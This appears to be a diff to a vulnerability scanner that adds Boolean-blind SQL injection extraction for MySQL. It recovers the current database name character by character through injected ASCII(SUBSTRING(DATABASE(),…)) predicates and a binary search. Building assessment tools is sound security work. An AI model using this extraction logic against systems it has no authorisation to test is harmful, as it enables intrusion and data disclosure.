@@ -445,6 +445,8 @@ def assess_get_parameter(url: str, parameter: str, baseline: ScannerObservation,
             and true_hashes[0] == true_hashes[1] == base_hash
             and false_hashes[0] == false_hashes[1] and false_hashes[0] != base_hash):
             boolean_confirmed_pair = pair_name
+            boolean_true_suffix = true_suffix
+            boolean_false_hash = false_hashes[0]
             findings.append(_finding(url, parameter, f"Boolean SQL injection ({context.context})",
                 "high", 90, "Repeated true conditions matched baseline; repeated false conditions produced a stable differential.",
                 {"method":"GET","detection":"active_boolean_differential",
@@ -469,6 +471,8 @@ def assess_get_parameter(url: str, parameter: str, baseline: ScannerObservation,
         confirmed_variant=boolean_confirmed_pair,
     )
 
+    boolean_true_suffix: str | None = None
+    boolean_false_hash: str | None = None
     # Correlate newly introduced, repeatable DBMS error signatures.
     base_body = baseline.body.decode("utf-8", errors="replace")
     base_signals = analyze_sql_error_signals(base_body).signals
@@ -827,15 +831,100 @@ def assess_get_parameter(url: str, parameter: str, baseline: ScannerObservation,
         enumeration_failure = (
             "Skipped: metadata-only enumeration requires an identified DBMS profile and a confirmed UNION result shape."
         )
+    boolean_database_name: str | None = None
+    boolean_extraction_attempted = False
+    boolean_extraction_failure = ""
+    if vendor == "mysql" and union_column_count is None and boolean_confirmed_pair and boolean_true_suffix:
+        # A repeatable Boolean oracle can recover a bounded scalar metadata
+        # value even when a shared parameter feeds incompatible UNION queries.
+        # Every predicate is evaluated twice and must match the established
+        # true/false response classes exactly.
+        boolean_extraction_attempted = True
+        true_hash = _digest(baseline, selected, selected + boolean_true_suffix)
+        false_hash = boolean_false_hash
+
+        def boolean_predicate_result(predicate: str, repetition: int) -> bool | None:
+            if "'1'='1" in boolean_true_suffix:
+                suffix = boolean_true_suffix.replace(
+                    "'1'='1", f"({predicate}) AND '1'='1", 1
+                )
+            elif "1=1" in boolean_true_suffix:
+                suffix = boolean_true_suffix.replace("1=1", f"({predicate})", 1)
+            else:
+                return None
+            candidate = selected + suffix
+            observed = send(candidate, "enumeration", repetition)
+            if observed.status_code != baseline.status_code or _body_has_sql_error(
+                observed.body.decode("utf-8", errors="replace")
+            ):
+                return None
+            digest = _digest(observed, selected, candidate)
+            if digest == true_hash:
+                return True
+            if false_hash is not None and digest == false_hash:
+                return False
+            return None
+
+        def recover_integer(expression: str, low: int, high: int, counter: list[int]) -> int | None:
+            while low < high:
+                middle = (low + high) // 2
+                outcomes = [
+                    boolean_predicate_result(f"({expression})>{middle}", counter[0] + index + 1)
+                    for index in (0, 1)
+                ]
+                counter[0] += 2
+                if outcomes[0] is None or outcomes[0] != outcomes[1]:
+                    return None
+                if outcomes[0]:
+                    low = middle + 1
+                else:
+                    high = middle
+            return low
+
+        request_counter = [0]
+        length = recover_integer("LENGTH(DATABASE())", 0, 64, request_counter)
+        recovered = []
+        if length is not None:
+            for position in range(1, length + 1):
+                codepoint = recover_integer(
+                    f"ASCII(SUBSTRING(DATABASE(),{position},1))",
+                    32, 126, request_counter,
+                )
+                if codepoint is None:
+                    recovered = []
+                    break
+                recovered.append(chr(codepoint))
+        if length is not None and len(recovered) == length and recovered:
+            boolean_database_name = "".join(recovered)
+            enumeration_attempted = True
+            enumeration_confirmed = True
+            enumeration_database = boolean_database_name
+            findings.append(_finding(
+                url, parameter, "Current database metadata exposed (mysql, Boolean-based)",
+                "info", 80,
+                "A bounded database identifier was recovered through repeatable Boolean response classes; no application records were queried.",
+                {"method":"GET","detection":"dbms_database_metadata",
+                 "technique":"boolean_blind_metadata","dbms":"mysql",
+                 "database_name":boolean_database_name,"payload_values_stored":False},
+            ))
+        else:
+            boolean_extraction_failure = (
+                "Boolean oracle was confirmed, but repeatable scalar metadata predicates did not produce a complete database identifier."
+            )
+    elif union_column_count is None and boolean_confirmed_pair:
+        boolean_extraction_failure = (
+            "Boolean-based metadata extraction is currently implemented only for the MySQL profile."
+        )
+
     # Hard invariant: this assessment currently has a UNION-only metadata
     # extractor. Never report enumeration as attempted when no UNION shape was
     # established, even if another SQLi technique was confirmed.
-    if union_column_count is None:
-        enumeration_attempted = False
+    if union_column_count is None and not enumeration_confirmed:
+        enumeration_attempted = boolean_extraction_attempted
         enumeration_confirmed = False
         enumeration_version = None
         enumeration_database = None
-        enumeration_failure = (
+        enumeration_failure = boolean_extraction_failure or (
             "Not attempted: injection was detected, but no supported metadata "
             "extraction channel is established. UNION-based extraction is unavailable."
         )
@@ -920,8 +1009,13 @@ def assess_get_parameter(url: str, parameter: str, baseline: ScannerObservation,
             reason="No error-based metadata extraction adapter is implemented.",
         ),
         channel_assessment(
-            "boolean", tested=True, supported=False,
-            reason="No Boolean-based metadata extraction adapter is implemented.",
+            "boolean",
+            tested=boolean_extraction_attempted,
+            supported=True,
+            verification_passed=boolean_database_name is not None,
+            independent_result=boolean_database_name is not None,
+            valid_result_count=int(boolean_database_name is not None),
+            reason=boolean_extraction_failure,
         ),
         channel_assessment(
             "union",
